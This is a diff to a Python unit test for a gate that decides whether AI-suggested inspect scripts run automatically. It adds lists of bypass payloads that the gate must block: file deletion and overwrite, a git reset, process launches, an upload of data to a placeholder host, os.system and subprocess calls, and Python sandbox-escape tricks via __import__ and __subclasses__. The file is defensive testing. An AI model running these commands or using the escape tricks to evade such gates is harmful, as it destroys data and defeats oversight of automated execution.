@@ -517,26 +517,77 @@ class Enhancements(unittest.TestCase):
 
     def test_should_auto_run_inspect(self):
         orig_flag = r.CFG.get("auto_run_inspects", True)
+        orig_hints = r.CFG.get("source_title_hints", ["AI Studio"])
         try:
             r.CFG["auto_run_inspects"] = True
-            inspect_plan = {"kind": "inspect", "runner": "powershell", "risk": "low"}
-            patch_plan = {"kind": "patch", "runner": "powershell", "risk": "medium"}
+            r.CFG["source_title_hints"] = ["AI Studio"]
+            inspect_ps = {"kind": "inspect", "runner": "powershell", "risk": "low"}
+            inspect_py = {"kind": "inspect", "runner": "python", "risk": "low"}
+            repo_map_ps = {"kind": "repo_map", "runner": "powershell", "risk": "low"}
+            patch_ps = {"kind": "patch", "runner": "powershell", "risk": "medium"}
 
-            safe_ctx = (
-                "python __ctx.py; if ($LASTEXITCODE -eq 0) "
-                "{ Get-Content inspect_ctx.txt -Raw | Set-Clipboard; Remove-Item __ctx.py }"
+            valid_ps_ctx = (
+                "$code = @'\n"
+                "from pathlib import Path\n"
+                "txt = Path('app.py').read_text(encoding='utf-8').splitlines()\n"
+                "out = '\\n'.join(f'{i}: {ln}' for i, ln in enumerate(txt, 1))\n"
+                "Path('inspect_ctx.txt').write_text(out, encoding='utf-8')\n"
+                "'@; [IO.File]::WriteAllText(\"$PWD\\__ctx.py\", $code, (New-Object Text.UTF8Encoding $false)); "
+                "python __ctx.py; if ($LASTEXITCODE -eq 0) { Get-Content inspect_ctx.txt -Raw -Encoding UTF8 | Set-Clipboard; Remove-Item __ctx.py }"
             )
-            self.assertTrue(r.should_auto_run_inspect(inspect_plan, safe_ctx, True, True, self.repo))
-            self.assertFalse(r.should_auto_run_inspect(inspect_plan, safe_ctx, False, True, self.repo))  # manual load
-            self.assertFalse(r.should_auto_run_inspect(inspect_plan, safe_ctx, True, False, self.repo))  # unknown app
-            self.assertFalse(r.should_auto_run_inspect(patch_plan, safe_ctx, True, True, self.repo))     # never patches
-            self.assertFalse(r.should_auto_run_inspect(inspect_plan, "Remove-Item app.py", True, True, self.repo))
-            self.assertFalse(r.should_auto_run_inspect(inspect_plan, "curl http://x.com", True, True, self.repo))
+            valid_py_ctx = (
+                "from pathlib import Path\n"
+                "lines = Path('app.py').read_text(encoding='utf-8').splitlines()\n"
+                "Path('inspect_ctx.txt').write_text('\\n'.join(lines), encoding='utf-8')\n"
+            )
+            valid_repo_map = "python -m scripts.repo_map"
+
+            self.assertTrue(r.should_auto_run_inspect(inspect_ps, valid_ps_ctx, True, True, self.repo))
+            self.assertTrue(r.should_auto_run_inspect(inspect_py, valid_py_ctx, True, True, self.repo))
+            self.assertTrue(r.should_auto_run_inspect(repo_map_ps, valid_repo_map, True, True, self.repo))
+
+            # Context / flag / source gates
+            self.assertFalse(r.should_auto_run_inspect(inspect_ps, valid_ps_ctx, False, True, self.repo))
+            self.assertFalse(r.should_auto_run_inspect(inspect_ps, valid_ps_ctx, True, False, self.repo))
+            self.assertFalse(r.should_auto_run_inspect(patch_ps, valid_ps_ctx, True, True, self.repo))
+            r.CFG["source_title_hints"] = []
+            self.assertFalse(r.should_auto_run_inspect(inspect_ps, valid_ps_ctx, True, True, self.repo))
+            r.CFG["source_title_hints"] = ["AI Studio"]
+
+            # All 11 audit bypass vectors (each mentioning inspect_ctx.txt) MUST be blocked
+            attacks_ps = [
+                "# inspect_ctx.txt\nMove-Item a.py b.py",
+                "# inspect_ctx.txt\n[IO.File]::Delete('a.py')",
+                "# inspect_ctx.txt\nStart-Process calc.exe",
+                "# inspect_ctx.txt\ngit checkout .",
+                "# inspect_ctx.txt\nSet-Content app.py 'hacked'",
+                "# inspect_ctx.txt\ndel app.py",
+                "# inspect_ctx.txt\n(New-Object Net.WebClient).UploadString('http://x', 'd')",
+                "# inspect_ctx.txt\nRemove-Item -Recurse src",
+                "python __ctx.py; # inspect_ctx.txt",  # pre-existing unknown __ctx.py
+                valid_ps_ctx + "; Start-Process calc",  # trailing injection
+            ]
+            for atk in attacks_ps:
+                self.assertFalse(r.should_auto_run_inspect(inspect_ps, atk, True, True, self.repo), atk)
+
+            attacks_py = [
+                "# inspect_ctx.txt\nimport subprocess\nsubprocess.run(['calc'])",
+                "# inspect_ctx.txt\nimport os\nos.system('calc')",
+                "# inspect_ctx.txt\nopen('app.py', 'w').write('x')",
+                "# inspect_ctx.txt\nfrom pathlib import Path\nPath('app.py').write_text('x')",
+                "# inspect_ctx.txt\ngetattr(__import__('os'), 'system')('calc')",
+                "# inspect_ctx.txt\n().__class__.__mro__[1].__subclasses__()",
+            ]
+            for atk in attacks_py:
+                self.assertFalse(r.should_auto_run_inspect(inspect_py, atk, True, True, self.repo), atk)
+
+            self.assertFalse(r.should_auto_run_inspect(repo_map_ps, "python -m scripts.repo_map; Remove-Item a", True, True, self.repo))
 
             r.CFG["auto_run_inspects"] = False
-            self.assertFalse(r.should_auto_run_inspect(inspect_plan, safe_ctx, True, True, self.repo))
+            self.assertFalse(r.should_auto_run_inspect(inspect_ps, valid_ps_ctx, True, True, self.repo))
         finally:
             r.CFG["auto_run_inspects"] = orig_flag
+            r.CFG["source_title_hints"] = orig_hints
 
 if __name__ == "__main__":
     unittest.main(verbosity=1)
